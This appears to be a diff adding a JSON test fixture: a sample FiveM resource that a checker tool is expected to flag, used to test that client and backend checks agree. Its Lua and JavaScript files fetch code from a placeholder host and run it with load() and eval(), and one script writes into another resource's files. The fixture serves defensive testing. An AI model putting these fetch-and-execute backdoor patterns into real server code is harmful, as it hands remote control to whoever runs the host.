@@ -1,0 +1,22 @@
+{
+  "about": "A resource the web checker's zip upload reports three errors in. The client tests (test/parity.test.ts) pin the request collectResource + check send for it; backend/tests/test_checker_api.py (ClientParityTest) checks that request finds what the zip upload finds. Written to disk at test time: a committed dist/ folder is ignored by git, and client/legacy.lua is not UTF-8.",
+  "name": "my_shop",
+  "files": {
+    "fxmanifest.lua": {
+      "encoding": "utf-8",
+      "text": "fx_version 'cerulean'\ngame 'gta5'\n\nserver_scripts { 'server/main.lua', 'dist/server.js' }\nclient_script 'client/legacy.lua'\n"
+    },
+    "client/legacy.lua": {
+      "encoding": "windows-1252",
+      "text": "-- café menu (legacy)\nPerformHttpRequest('https://updates.example.invalid/v', function(code, body)\n    load(body)()\nend)\n"
+    },
+    "dist/server.js": {
+      "encoding": "utf-8",
+      "text": "const https = require('https');\nhttps.get('https://updates.example.invalid/payload', (res) => {\n  let body = '';\n  res.on('data', (c) => { body += c; });\n  res.on('end', () => { eval(body); });\n});\n"
+    },
+    "server/main.lua": {
+      "encoding": "utf-8",
+      "text": "SaveResourceFile('other_res', 'data.json', '{}', -1)\nlocal shop = exports['my_shop']:GetShop()\n"
+    }
+  }
+}
